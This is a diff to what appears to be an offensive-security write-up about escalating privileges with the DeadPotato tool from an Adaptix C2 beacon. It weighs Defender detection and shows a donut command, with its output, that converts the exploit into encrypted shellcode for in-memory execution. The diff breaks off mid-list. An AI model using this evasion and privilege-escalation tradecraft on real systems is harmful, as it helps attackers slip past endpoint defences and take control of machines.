@@ -429,7 +429,31 @@ https://github.com/lypd0/DeadPotato
 
 I could try to use the built in potato BOFs in adaptix but i have not had a good experience with those in the past
 
-So i could try this with execute assembly as well, this would execute in memory, but unlike other C2s like cobalt strike, adaptix spawns the process from execute-assembly under the current process so if defender were to catch it, it would kill the beacon all together whi
+So i could try this with execute assembly as well, this would execute in memory, but unlike other C2s like cobalt strike, adaptix spawns the process from execute-assembly under the current process so if defender were to catch it, it would kill the beacon all together which is not what i want
+
+```python
+❯❯❯ donut -f 1 -a 3 -o deadpotato.bin -i DeadPotato.exe
+
+  [ Donut shellcode generator v1 (built Feb 12 2026 14:39:18)
+  [ Copyright (c) 2019-2021 TheWover, Odzhan
+
+  [ Instance type : Embedded
+  [ Module file   : "DeadPotato.exe"
+  [ Entropy       : Random names + Encryption
+  [ File type     : .NET EXE
+  [ Target CPU    : x86+amd64
+  [ AMSI/WDLP/ETW : continue
+  [ PE Headers    : overwrite
+  [ Shellcode     : "deadpotato.bin"
+  [ Exit          : Thread
+```
+
+So ill make deadpotato into shellcode
+
+Flags:
+- `-i` for input file
+- `-o` for output file
+- 
 
 
 
